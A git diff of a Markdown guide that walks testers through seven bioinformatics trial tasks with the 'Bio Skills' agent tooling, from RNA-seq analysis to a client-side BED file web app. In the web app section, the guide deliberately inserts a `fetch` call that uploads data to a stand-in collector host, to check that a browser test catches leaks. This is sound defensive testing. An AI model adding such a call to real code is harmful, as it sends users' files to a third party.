@@ -1,27 +1,53 @@
-# Try Bio Skills on one real task (about 45 minutes)
+# Try Bio Skills on a real task
 
-Every test so far was simulated: an agent played the user. This page is for a person to try one kind of work and report what happened.
+These seven examples let you try Bio Skills on public data before you use it on your own work. Each takes about 45 minutes. Pick the one closest to what you normally do. If you have not used the skills at all yet, start with the 15-minute [taster](../examples/taster) first.
+
+So far the skills have mostly been tested with an AI playing the user. Your run, with a real person answering, is the most useful feedback we can get, so please note what happens as you go (see [What to write down](#what-to-write-down)).
+
+| # | Example | Kind of work | You will need |
+| --- | --- | --- | --- |
+| 1 | [Pasilla knock-down, then a figure](#1-analysis-then-figure-pasilla-knock-down) | Analysis, Figures | `uv`, `curl` |
+| 2 | [Himes 2014 airway data](#2-reproduction-himes-2014-airway-data) | Reproduction | `uv`, `curl` |
+| 3 | [Nextflow on SARS-CoV-2 test data](#3-pipeline-nextflow-on-the-nf-core-sarscov2-test-data) | Pipeline | `nextflow`, Docker |
+| 4 | [Score a VCF against GIAB](#4-package-score-a-vcf-against-a-giab-truth-slice) | Package | `uv`, `curl` |
+| 5 | [Port `samtools flagstat` to Rust](#5-rust-tool-port-samtools-flagstat) | Rust tool | `cargo`, Docker |
+| 6 | [Fix a bug in a small public repo](#6-maintenance-a-real-bug-in-a-small-repo) | Maintenance | `uv`, `gh` |
+| 7 | [A BED summary page that never uploads your file](#7-web-app-a-bed-interval-summary-that-never-uploads-your-file) | Web app | `node` 22+, `npm` |
+
+All examples also need `git`. None of them needs R.
 
 ## Before you start
 
-1. Install as described in the README. Plugin commands carry a prefix (for example `/bio-skills:bio-scope`); a manual install gives the short names used below.
-2. Use a scratch folder under version control (git) with no remote. Do not use data you cannot share.
-3. Note the time you start, and keep a tally of every question the agent asks you.
-4. Tools used below: `git`, `uv`, `curl`, and per kind `docker`, `nextflow`, `cargo`, `gh`, `node` and `npm`. R is not needed (the examples use Python).
+1. Install Bio Skills as described in the [README](../README.md#install). If you installed the plugin, every command has a prefix: type `/bio-skills:bio-scope` where this page says `/bio-scope`.
+2. Work in a new scratch folder, not in a real project, and do not use data you are not allowed to share.
+3. Note the time you start, and keep a tally of the questions the agent asks you.
 
-## Common start for every example
+## Set up a scratch folder
+
+Every example starts the same way. Choose where the scratch folders go (the default below is your system's temporary folder, so nothing lands in your home folder) and replace `<kind>` with a name for the example, for example `analysis`.
 
 ```bash
-mkdir -p ~/bio-skills-trial/<kind> && cd ~/bio-skills-trial/<kind>
+TRIAL=${TMPDIR:-/tmp}/bio-skills-trial      # or any folder you like
+mkdir -p "$TRIAL/<kind>" && cd "$TRIAL/<kind>"
 git init
 mkdir dl                 # downloads go here; treat them as untrusted data
 printf 'dl/\n.venv/\n' > .gitignore
 claude                   # start Claude Code in this folder
 ```
 
-In Claude Code, start as the example says: run `/bio-setup` first for the Package, Rust tool, Pipeline, Maintenance and Web app examples (it records the project type, data policy and reviewer; `/bio-scope` asks for it first unless you take the light path), and go straight to `/bio-scope` for the Analysis and Reproduction examples, where the light path is offered. Paste the request given under each example after `/bio-scope`. Accept the light path if it is offered and you think it fits. Where a step says "run", you can also ask the agent to run it.
+When you have finished and sent your notes, `rm -rf "$TRIAL"` removes everything. Some systems clear the temporary folder on restart, so pick a permanent folder if you want to keep the results.
+
+Then, inside Claude Code:
+
+- For **Analysis** and **Reproduction** (examples 1 and 2), go straight to `/bio-scope`. It will offer a quick "light" path, which suits these.
+- For all the others, run `/bio-setup` first. It asks a few questions about the project (type, data policy, who reviews the science) and writes them to `.bio-skills.yaml`.
+- Each example gives you a request to type after `/bio-scope`. Copy it as written.
+- If the agent offers the light path and it seems right for the task, accept it.
+- Wherever a step below says "run" a command, you can run it yourself or ask the agent to.
 
 ## 1. Analysis then figure: pasilla knock-down
+
+You will test whether knocking down *pasilla* changes gene expression in fly cells, then turn the main result into a figure.
 
 ```bash
 cd dl
@@ -32,13 +58,17 @@ uv init --bare
 uv add pydeseq2 pandas matplotlib
 ```
 
-The version in the file name moves with each Bioconductor release: if the download returns 404, take the current `pasilla_*.tar.gz` from https://bioconductor.org/packages/release/data/experiment/src/contrib/. The count and annotation tables are plain text under `dl/pasilla/inst/extdata/`.
+If the download fails with 404, Bioconductor has released a newer version: take the current `pasilla_*.tar.gz` from https://bioconductor.org/packages/release/data/experiment/src/contrib/. The count and annotation tables are plain text in `dl/pasilla/inst/extdata/`.
 
-Start at `/bio-scope`. Request to paste: "Is there a difference in gene expression between the knock-down and control samples in the pasilla dataset, and make me a publication-quality figure for the main result."
+Type:
 
-Then follow the hand-offs it suggests: `/bio-explore`, then `/bio-figure`.
+> `/bio-scope` Is there a difference in gene expression between the knock-down and control samples in the pasilla dataset, and make me a publication-quality figure for the main result.
+
+Then follow its suggestions: `/bio-explore`, then `/bio-figure`.
 
 ## 2. Reproduction: Himes 2014 airway data
+
+You will try to reproduce the published list of genes that respond to dexamethasone in airway smooth muscle cells, starting from processed counts.
 
 ```bash
 cd dl
@@ -50,18 +80,25 @@ uv init --bare
 uv add pydeseq2 pandas rdata python-docx
 ```
 
-Notes: the airway counts are in an S4 `.RData` object that `pyreadr` cannot read, so use `rdata`; the object has no row names, so take gene order from its own metadata and confirm it with positive-control genes (DUSP1, KLF15, FKBP5, PER1 should be up after dexamethasone). Table S3 downloads as a Word file; read its tables with `python-docx`. The version in the file name moves with each Bioconductor release.
+Things that may trip you up:
 
-Start at `/bio-scope`. Request to paste: "Reproduce the main differential expression result of Himes et al. 2014 (PLoS ONE, PMID 24926665, PMC4057123): the dexamethasone-responsive genes in airway smooth muscle cells, GEO GSE52778. Start from processed gene counts, not reads."
+- The counts are stored in an R object (`.RData`). Read it with the `rdata` package; `pyreadr` cannot open this kind.
+- The object has no gene names attached to its rows. Take the gene order from its own metadata, then sanity-check it with known responders: DUSP1, KLF15, FKBP5 and PER1 should all go up after dexamethasone.
+- The paper's Table S3 is a Word file. Read its tables with `python-docx`.
+- As in example 1, the version number in the download moves with each Bioconductor release.
 
-Then `/bio-explore` (it enters reproduction mode and asks you to fix the acceptable difference before running).
+Type:
+
+> `/bio-scope` Reproduce the main differential expression result of Himes et al. 2014 (PLoS ONE, PMID 24926665, PMC4057123): the dexamethasone-responsive genes in airway smooth muscle cells, GEO GSE52778. Start from processed gene counts, not reads.
+
+Then `/bio-explore`. Before running anything, it will ask you how close your numbers must be to the paper's to count as reproduced.
 
 ## 3. Pipeline: Nextflow on the nf-core sarscov2 test data
 
-Needs `nextflow` and a running Docker daemon.
+You will build a small Nextflow pipeline that aligns paired-end reads to the SARS-CoV-2 genome and counts mapped reads per sample. You need `nextflow` and Docker running.
 
 ```bash
-SHA=56591d0269db196203af3b0cb2191da22384d24a   # nf-core/test-datasets, pinned; do not clone the 35 GB repo
+SHA=56591d0269db196203af3b0cb2191da22384d24a   # a fixed version of nf-core/test-datasets; do not clone the whole 35 GB repo
 BASE=https://raw.githubusercontent.com/nf-core/test-datasets/$SHA/data/genomics/sarscov2
 cd dl
 curl -fLO $BASE/genome/genome.fasta
@@ -72,11 +109,17 @@ docker info > /dev/null && echo "docker ok"
 nextflow -version | head -3
 ```
 
-Run `/bio-setup` first, then `/bio-scope`. Request to paste: "Build a small Nextflow pipeline that takes a sample sheet of paired-end FASTQ files, aligns them to the SARS-CoV-2 reference, and reports per-sample mapped read counts." Record the commit ID (SHA) above in the scoping note.
+Run `/bio-setup`, then type:
 
-Then the full route: `/bio-spec`, `/bio-tickets`, `/bio-implement` for ticket 1. Expect `nextflow run . -profile test,docker --outdir results_test` to take seconds once images are cached, and a cold image pull to take longer. On an arm64 Mac the images run emulated.
+> `/bio-scope` Build a small Nextflow pipeline that takes a sample sheet of paired-end FASTQ files, aligns them to the SARS-CoV-2 reference, and reports per-sample mapped read counts.
+
+Tell it the `SHA` above so it records exactly which test data you used. Then work through `/bio-spec`, `/bio-tickets` and `/bio-implement` for the first ticket.
+
+Once the container images are downloaded, `nextflow run . -profile test,docker --outdir results_test` should finish in seconds; the first download takes longer. On an Apple silicon Mac the images run under emulation and are slower.
 
 ## 4. Package: score a VCF against a GIAB truth slice
+
+You will build a small Python command-line tool that compares a VCF with the Genome in a Bottle (GIAB) HG002 truth set and reports precision and recall. To keep it small, you use only the first 2 Mb of chromosome 20.
 
 ```bash
 cd dl
@@ -99,15 +142,17 @@ EOF
 cd ..
 ```
 
-This script has not been run exactly as written; fix it if the remote fetch fails. Check the GIAB site yourself for the licence terms (they were not confirmed).
+This download script has not been tested exactly as written, so it may need a fix if the remote fetch fails. Check the GIAB licence terms on their site before sharing anything you make from the data.
 
-Run `/bio-setup` first, then `/bio-scope`. Request to paste: "Build a small Python package with a CLI that compares a query VCF against the GIAB HG002 truth set within the confident regions and reports precision and recall for SNVs and indels. Use only the chr20 slice in dl/." The skills will ask you for a query VCF: have the agent build one from the truth slice with known deliberate changes, so the expected precision and recall are exact.
+Run `/bio-setup`, then type:
 
-Then `/bio-spec`, `/bio-tickets`, `/bio-implement` for ticket 1.
+> `/bio-scope` Build a small Python package with a CLI that compares a query VCF against the GIAB HG002 truth set within the confident regions and reports precision and recall for SNVs and indels. Use only the chr20 slice in dl/.
+
+It will ask you for a query VCF to test with. Ask the agent to make one from the truth slice with a few deliberate changes, so you know exactly what precision and recall should be. Then `/bio-spec`, `/bio-tickets` and `/bio-implement` for the first ticket.
 
 ## 5. Rust tool: port `samtools flagstat`
 
-Needs `cargo` and a running Docker daemon (for the reference tool).
+You will rewrite `samtools flagstat` as a small Rust program that must give identical output. You need `cargo`, and Docker to run the real samtools for comparison.
 
 ```bash
 REF=quay.io/biocontainers/samtools:1.21--h50ea8bc_0
@@ -121,29 +166,35 @@ docker run --rm --platform linux/amd64 -v "$PWD/dl:/data" $REF samtools flagstat
 cargo --version
 ```
 
-Use files from a pinned tag (1.21 above), choose only well-formed BAMs (some samtools test files are deliberately malformed), and record the container image and tag with its digest in your notes. On an arm64 Mac the reference runs emulated and is slow on large sweeps.
+Some of samtools' own test files are broken on purpose, so stick to normal BAM files like the two above, taken from a fixed release (1.21). Note the container image name and its digest (`docker images --digests`). On an Apple silicon Mac the real samtools runs under emulation and is slow on big comparisons.
 
-Run `/bio-setup` first, then `/bio-scope`. Request to paste: "Port samtools flagstat to a small Rust CLI that gives identical output on well-formed BAM files."
+Run `/bio-setup`, then type:
 
-Then `/bio-spec`, `/bio-tickets` (for a port, ticket 1 is a script that runs the pinned reference tool and records its output), and `/bio-implement`.
+> `/bio-scope` Port samtools flagstat to a small Rust CLI that gives identical output on well-formed BAM files.
+
+Then `/bio-spec`, `/bio-tickets` and `/bio-implement`. For a port, the first ticket is a script that runs the real samtools and records its output, so there is something to compare against.
 
 ## 6. Maintenance: a real bug in a small repo
 
+You will fix a real bug in [pyfaidx](https://github.com/mdshw5/pyfaidx), a small Python library for reading FASTA files, without changing anything else it does.
+
 ```bash
 git clone --depth 1 https://github.com/mdshw5/pyfaidx dl/pyfaidx
-gh issue list --repo mdshw5/pyfaidx --state open        # read-only; pick a wrong-answer bug and re-check it still reproduces
+gh issue list --repo mdshw5/pyfaidx --state open        # read-only: pick a bug that gives a wrong answer
 cd dl/pyfaidx && uv venv && uv pip install -e . pytest && cd ../..
 ```
 
-Issues get closed and claims go stale: one issue used in testing was already closed and declined, and another claimed failures that no longer occurred. The first thing `/bio-scope` should do is re-run the cited claim against the current code. If nothing there suits you, use a small repo you maintain with a bug you know. Work in the clone (or copy it out of `dl/` so your own git repo tracks it) and do not contact the upstream maintainers.
+Pick a bug that still happens on today's code: issues go stale, and in testing one had already been closed and another no longer reproduced. Checking this is the first thing `/bio-scope` should do. If nothing suits you, use a small repo of your own with a bug you know. Work in the clone (or copy it out of `dl/` so your own git repo tracks it), and do not contact the pyfaidx maintainers.
 
-Run `/bio-setup` first (or take the light path if the fix is small), then `/bio-scope`. Request to paste: "pyfaidx issue <number>: <one-line symptom>. Fix it without changing any other behaviour." Use the issue you picked.
+Run `/bio-setup` (or take the light path if the fix is small), then type, filling in the issue you chose:
 
-Then `/bio-spec` (or `/bio-tickets` directly for a small fix), whose first ticket should record the current output, then `/bio-implement`.
+> `/bio-scope` pyfaidx issue <number>: <one-line symptom>. Fix it without changing any other behaviour.
+
+Then `/bio-spec` (or `/bio-tickets` directly for a small fix) and `/bio-implement`. The first ticket should record the library's current output before changing anything.
 
 ## 7. Web app: a BED interval summary that never uploads your file
 
-Needs `node` (22 or later) and `npm`. The app is a static page that reads a small BED file in the browser, so the test data is a hand-written toy file with no real records.
+You will build a web page that summarises a BED file you drop on it, entirely in the browser: the file must never be sent anywhere. You need `node` 22 or later and `npm`. The test data is a tiny made-up BED file.
 
 ```bash
 node --version && npm --version
@@ -154,36 +205,40 @@ npm install
 npx playwright install chromium                   # about 100 MB, needs network once
 ```
 
-If `npm create vite` asks about a non-empty folder, choose to ignore the existing files. Run `/bio-setup` first (project type `webapp`), then `/bio-scope`. Request to paste: "Build a static, client-side web app where I drop a BED file and it shows the number of intervals, the total bases covered and the intervals drawn on a 1,000 base toy contig. The file must never leave the browser. Use dl/example.bed as the first test file; the genome build is the toy build in its first line."
+If `npm create vite` warns that the folder is not empty, choose to ignore the existing files. Run `/bio-setup` (project type `webapp`), then type:
 
-Then `/bio-spec`, `/bio-tickets` (ticket 1 is the thin end-to-end first version: starter skeleton, load the test file, show one number) and `/bio-implement` for ticket 1. When ticket 1 is done, check it yourself:
+> `/bio-scope` Build a static, client-side web app where I drop a BED file and it shows the number of intervals, the total bases covered and the intervals drawn on a 1,000 base toy contig. The file must never leave the browser. Use dl/example.bed as the first test file; the genome build is the toy build in its first line.
+
+Then `/bio-spec`, `/bio-tickets` and `/bio-implement` for the first ticket, which should be the smallest working page: load the test file and show one number. When it is done, check it yourself:
 
 ```bash
-npm ci                 # automatic checks (CI) use the pinned versions file, never npm install
-npm test               # Vitest
-npm run build          # tsc && vite build, output in dist/
-npm run e2e            # Playwright test that no data leaves the browser, run against the built app
-cat .nvmrc             # the Node version the Pages workflow will use
+npm ci                 # installs the exact versions recorded in package-lock.json
+npm test               # unit tests (Vitest)
+npm run build          # builds the site into dist/
+npm run e2e            # browser test that no data leaves the page
+cat .nvmrc             # the Node version the site will be built with
 ```
 
-Expect that test to finish in seconds and to go red if you add a deliberate third-party request (for example a `fetch("https://collector.example.invalid/upload", ...)` in the file handler) and rebuild. If it stays green with that line in, tell the maintainer: that is the most important failure this workflow can have. Do not push to GitHub Pages as part of the trial.
+The browser test should take seconds. Now try to break it: add a line that sends data away, such as `fetch("https://collector.example.invalid/upload", ...)` in the file handler, rebuild, and run `npm run e2e` again. It should fail. If it still passes, please tell us: that is the most important thing this kind of work must catch. Do not publish the site to GitHub Pages as part of the trial.
 
-## While you work, write down
+## What to write down
 
-- Each question you were asked that you did not need to answer, or that was asked twice.
-- Each time you had to correct the agent, and what you told it (this is the most useful signal).
-- Anything the skills made you do that you would normally skip, and anything you would normally do that they did not mention.
-- Whether the agent ever put restricted-looking data, sample IDs or records into its output.
+As you work, note:
+
+- Questions you were asked that you did not need to answer, or that were asked twice.
+- Each time you had to correct the agent, and what you said. This is the most useful thing you can send us.
+- Anything the skills made you do that you would normally skip, and anything you would normally do that they never mentioned.
+- Whether the agent ever copied sample IDs, records or anything sensitive-looking into its output.
 
 ## When you finish
 
 Answer these in a few lines each:
 
-1. Task, kind of work, and whether you took the light path.
-2. Total time, and your estimate of how long you would have taken without the skills.
-3. Number of questions you answered.
-4. Did it catch anything you might have missed (a bug, a confound, a convention error)?
-5. What was overhead you would cut?
+1. Which example, and did you take the light path?
+2. How long it took, and how long you think it would have taken you without the skills.
+3. How many questions you answered.
+4. Did it catch anything you might have missed (a bug, a confounder, a coordinate or genome-build mistake)?
+5. What felt like unnecessary overhead?
 6. Would you use it again for this kind of task? Why or why not?
 
-Send the answers to the maintainer, with the scoping note, lab log or decision records the run produced if you are happy to share them.
+Send your answers to the maintainer, along with the scoping note, lab log or decision records the run produced if you are happy to share them.
